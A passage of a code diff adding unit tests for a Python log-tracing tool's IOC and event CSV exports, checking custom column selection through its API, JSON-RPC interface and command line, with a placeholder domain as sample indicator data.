+                self.assertEqual(rows_i[1][0], "c2.invalid")
+                self.assertEqual(rows_i[1][2], "web01")
+
+                ioc_u_csv = os.path.join(tmp, "ioc_u_custom.csv")
+                db.export_iocs_csv(["fqdn"], ioc_u_csv, unique=True, csv_columns=["hit_count", "ioc_value"])
+                with open(ioc_u_csv, encoding="utf-8", newline="") as fh:
+                    rows_u = list(csv.reader(fh))
+                self.assertEqual(rows_u[0], ["hit_count", "ioc_value"])
+                self.assertEqual(rows_u[1][1], "c2.invalid")
+
+            # RPC csv_columns + export_extract / export_iocs
+            rpc_ext = os.path.join(tmp, "rpc_ext.csv")
+            rpc_ioc = os.path.join(tmp, "rpc_ioc.csv")
+            reqs = [
+                {"id": 1, "method": "csv_columns"},
+                {"id": 2, "method": "export_extract", "params": {"scope": "leadup", "format": "csv", "path": rpc_ext, "event_id": eid, "csv_columns": ["host", "event_text"]}},
+                {"id": 3, "method": "export_iocs", "params": {"ioc_types": "fqdn", "path": rpc_ioc, "csv_columns": ["ioc_value", "ioc_type"]}},
+            ]
+            p_rpc = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                input="\n".join(json.dumps(r) for r in reqs) + "\n",
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_rpc.returncode, 0, p_rpc.stderr)
+            resps = [json.loads(ln) for ln in p_rpc.stdout.splitlines() if ln.strip()]
+            self.assertTrue(all(r["ok"] for r in resps), resps)
+            self.assertIn("extract", resps[0]["result"])
+            self.assertIn("ioc_unique", resps[0]["result"])
+            with open(rpc_ext, encoding="utf-8", newline="") as fh:
+                self.assertEqual(next(csv.reader(fh)), ["host", "event_text"])
+            with open(rpc_ioc, encoding="utf-8", newline="") as fh:
+                self.assertEqual(next(csv.reader(fh)), ["ioc_value", "ioc_type"])
+
+            # CLI --list-csv-columns & --csv-columns
+            p_list = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--list-csv-columns"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_list.returncode, 0, p_list.stderr)
+            for sname in ("trace:", "extract:", "ioc:", "ioc_unique:"):
+                self.assertIn(sname, p_list.stdout)
+
+            cli_case = os.path.join(tmp, "cli_case.csv")
+            p_cli_c = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "-o", cli_case, "--csv-columns", "rule_id,ts,hostname"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_cli_c.returncode, 0, p_cli_c.stderr)
+            with open(cli_case, encoding="utf-8", newline="") as fh:
+                self.assertEqual(next(csv.reader(fh)), ["rule_id", "ts", "hostname"])
+
+            cli_ioc = os.path.join(tmp, "cli_ioc.csv")
+            p_cli_i = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", log_p, "--extract", "fqdn", "--extract-out", cli_ioc, "--csv-columns", "ioc_value,ts", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_cli_i.returncode, 0, p_cli_i.stderr)
+            with open(cli_ioc, encoding="utf-8", newline="") as fh:
+                self.assertEqual(next(csv.reader(fh)), ["ioc_value", "ts"])
 
 
 if __name__ == "__main__":
